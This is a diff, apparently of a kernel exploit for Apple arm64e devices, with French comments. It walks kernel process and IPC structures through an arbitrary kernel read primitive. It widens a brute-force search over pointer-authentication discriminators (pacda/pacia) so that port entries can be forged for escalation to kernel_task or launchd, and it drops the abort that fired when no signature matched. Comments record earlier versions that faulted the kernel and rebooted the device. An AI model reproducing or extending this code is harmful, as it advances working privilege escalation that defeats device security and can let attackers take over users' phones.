@@ -306,22 +306,30 @@ static NSString *RCProcName(uint64_t proc) {
     return [NSString stringWithUTF8String:name] ?: @"?";
 }
 
-// The raw list head is a tagged pointer: try the plausible readings
-// and keep the one that yields a real process name and PID.
+// The raw list head is a tagged pointer: decode it the way THIS build encodes
+// pointers (39-bit VA, SMR tag in the low bits) and keep the reading that
+// yields a real process name and PID.
+//
+// v127: the previous version also tried three SYNTHESISED forms of the head
+// pointer, one of which -- (raw & 0x0000ffffffffffff) -- is not a canonical
+// address at all.  Reading candidate+0x60 there faults the kernel and reboots
+// the device: that is exactly how v109 died ("lecture a T + 161875*16 ou T etait
+// une tete de liste").  Only decoded, canonical candidates are read now.
 static uint64_t RCResolveProcHead(uint64_t raw, uint32_t *pidOut,
                                 NSString **nameOut) {
-    const uint64_t forms[4] = {
-        raw,
-        (raw & 0x0000ffffffffffffULL) | 0xffff000000000000ULL,
-        (raw & 0x0000ffffffffffffULL) | 0xffff800000000000ULL,
-        raw & 0x0000ffffffffffffULL,
+    const uint64_t kVA39 = 0x7fffffffffULL;
+    const uint64_t kSign39 = 0x4000000000ULL;
+    const uint64_t rawLow = raw & kVA39;
+    const uint64_t forms[2] = {
+        rawLow,
+        rawLow & ~UINT64_C(0x1F),
     };
-    for (NSUInteger index = 0; index < 4; ++index) {
+    for (NSUInteger index = 0; index < 2; ++index) {
         uint64_t candidate = forms[index];
+        if (candidate & kSign39) candidate |= ~kVA39;
         if (!candidate) continue;
-        uint64_t normalized = candidate | 0x0f00000000000000ULL;
-        if ((normalized & 0xffff800000000000ULL) !=
-            0xffff800000000000ULL) {
+        // garde : adresse canonique du noyau (bits 63..42 a 1) ou rien n'est lu
+        if ((candidate & 0xfffffc0000000000ULL) != 0xfffffc0000000000ULL) {
             continue;
         }
         uint32_t pid = 0;
@@ -1646,7 +1654,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v126: B1b -- la signature de ie_object est-elle reproductible ici ?
+    // v127: B1b -- la signature de ie_object est-elle reproductible ici ?
     //
     // v121 a etabli la geometrie exacte:
     //   - table = decSMR39(space+0x48), stride 0x18, entree = ie_object(8) +
@@ -1725,7 +1733,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
         b1bOps++;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v126 task=%#llx procRo=%#llx proc=%#llx ops=%d",
+            @"B1b_SYNC v127 task=%#llx procRo=%#llx proc=%#llx ops=%d",
             taskAddr, myProcRo, p, b1bOps]];
         if (![self chainLooksLikeKernelPointer:taskAddr]) {
             [self writeRunLog:@"B1b ABORT bad task"];
@@ -1852,7 +1860,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 (eNext == row[5]) ? 1 : 0, b1bOps]];
         }
 
-        // ===== S6: la signature est-elle reproductible ? =====
+        // ===== S6: la signature est-elle reproductible ? (recherche elargie) =====
+        // v127 a montre que pacda est devenu actif (binaire arm64e) mais que
+        // la famille de modificateur de l'amont ne donne rien sur 65536
+        // discriminateurs.  On elargit : une seconde position du
+        // discriminant (bits 40..63, la ou la signature est*e* ecrite) et un
+        // modificateur constant.  Toujours aucune ecriture tant que rien n'est
+        // trouve : le forge ne s'execute que sur une correspondance reelle.
         {
             uint64_t plainA = dec39(objRaw);
             uint64_t stripped = xpacd(objRaw);
@@ -1861,50 +1875,88 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 objRaw, stripped, plainA, (stripped == plainA) ? 1 : 0]];
             if (stripped == plainA) nKeyHit++;
 
-            uint64_t plains[3] = { plainA, t38, t30 };
-            const char *names[3] = { "dec39", "task+0x38", "task+0x30" };
-            uint64_t lowAddr = entryAddr & UINT64_C(0x0000ffffffffffff);
-            for (int pi = 0; pi < 3; pi++) {
+            uint64_t smrA = (plainA & ~UINT64_C(0x1F)) | kSign39;
+            uint64_t plains[4] = { plainA, smrA, t38, t30 };
+            const char *names[4] = { "dec39", "smr", "task+0x38", "task+0x30" };
+            uint64_t low48 = entryAddr & UINT64_C(0x0000ffffffffffff);
+            uint64_t low40 = entryAddr & UINT64_C(0x000000ffffffffff);
+
+            for (int pi = 0; pi < 4; pi++) {
                 uint64_t plain = plains[pi];
                 if (![self chainLooksLikeKernelPointer:plain]) continue;
-                if (plain == plainA && pi > 0) continue;
+                if (pi > 1 && plain == plainA) continue;
+
+                // famille 1 : l'amont, (adresse & 48 bits) | (disc << 48)
                 for (uint32_t d = 0; d <= 0xFFFF; d++) {
-                    uint64_t mod = lowAddr | ((uint64_t)d << 48);
+                    uint64_t mod = low48 | ((uint64_t)d << 48);
                     if (pacda(plain, mod) == objRaw) {
                         if (!nDiscHit) foundDisc = d;
                         nDiscHit++;
-                        if (nDiscHit <= 6)
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S6_HIT_PACDA plain=%s(%#llx) d=%#x mod=%#llx",
-                                names[pi], plain, d, mod]];
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F1 plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
                     }
                     if (pacia(plain, mod) == objRaw) {
                         if (!nDiscHit) foundDisc = d;
                         nDiscHit++;
-                        if (nDiscHit <= 6)
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S6_HIT_PACIA plain=%s(%#llx) d=%#x mod=%#llx",
-                                names[pi], plain, d, mod]];
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F1I plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
+                    }
+                }
+
+                // famille 2 : discriminant sur 24 bits a la position de la
+                // signature (bits 40..63), adresse sur 40 bits
+                for (uint32_t d = 0; d <= 0xFFFFFF; d++) {
+                    uint64_t mod = low40 | ((uint64_t)d << 40);
+                    if (pacda(plain, mod) == objRaw) {
+                        if (!nDiscHit) foundDisc = d;
+                        nDiscHit++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F2 plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
+                    }
+                    if (pacia(plain, mod) == objRaw) {
+                        if (!nDiscHit) foundDisc = d;
+                        nDiscHit++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F2I plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
+                    }
+                }
+
+                // famille 3 : modificateur constant
+                for (uint32_t d = 0; d <= 0xFFFFFF; d++) {
+                    uint64_t mod = (uint64_t)d;
+                    if (pacda(plain, mod) == objRaw) {
+                        if (!nDiscHit) foundDisc = d;
+                        nDiscHit++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F3 plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
+                    }
+                    if (pacia(plain, mod) == objRaw) {
+                        if (!nDiscHit) foundDisc = d;
+                        nDiscHit++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S6_HIT_F3I plain=%s(%#llx) d=%#x mod=%#llx",
+                            names[pi], plain, d, mod]];
                     }
                 }
             }
+
             for (uint32_t d = 0; d < 3; d++) {
-                uint64_t mod = lowAddr | ((uint64_t)d << 48);
+                uint64_t mod = low48 | ((uint64_t)d << 48);
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S6_SAMPLE d=%#x pacda=%#llx pacia=%#llx",
                     d, pacda(plainA, mod), pacia(plainA, mod)]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S6_SIG entryAddr=%#llx lowAddr=%#llx keyHits=%d discHits=%d firstDisc=%#x",
-                entryAddr, lowAddr, nKeyHit, nDiscHit, foundDisc]];
+                @"S6_SIG entryAddr=%#llx low48=%#llx low40=%#llx keyHits=%d "
+                @"discHits=%d firstDisc=%#x",
+                entryAddr, low48, low40, nKeyHit, nDiscHit, foundDisc]];
             sigOK = (nDiscHit > 0);
         }
-        if (!sigOK) {
-            [self writeRunLog:@"S6 ABORT signature non reproductible"];
-            goto b1b_done;
-        }
-        ipcSpace = space;
-        ipcTable = table;
 
         // ===== S7: launchd =====
         if ([self chainLooksLikeKernelPointer:launchdProcRo]) {
@@ -2005,7 +2057,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         tblWords = NULL;
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v126: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v127: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
